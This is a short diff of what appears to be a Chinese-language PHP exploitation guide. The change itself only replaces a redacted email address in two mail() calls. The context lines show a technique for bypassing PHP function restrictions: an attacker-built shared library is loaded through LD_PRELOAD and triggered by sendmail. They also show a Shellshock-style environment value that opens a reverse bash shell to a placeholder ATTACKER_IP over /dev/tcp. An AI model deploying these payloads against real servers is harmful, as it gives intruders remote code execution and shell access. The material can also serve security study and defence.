@@ -1135,7 +1135,7 @@ system('gcc -shared -fPIC /tmp/exploit.c -o /tmp/exploit.so');
 
 // 触发执行
 putenv("LD_PRELOAD=/tmp/exploit.so");
-mail("<EMAIL-REDACTED>", "test", "test");  // mail()会启动sendmail进程
+mail("a@a.com", "test", "test");  // mail()会启动sendmail进程
 ?>
 ```
 
@@ -1160,7 +1160,7 @@ system("bash -c 'echo test'");
 
 // 或通过mail函数
 putenv("PHP_TEST=() { :; }; /bin/bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1");
-mail("<EMAIL-REDACTED>", "test", "test");
+mail("a@a.com", "test", "test");
 ?>
 ```
 
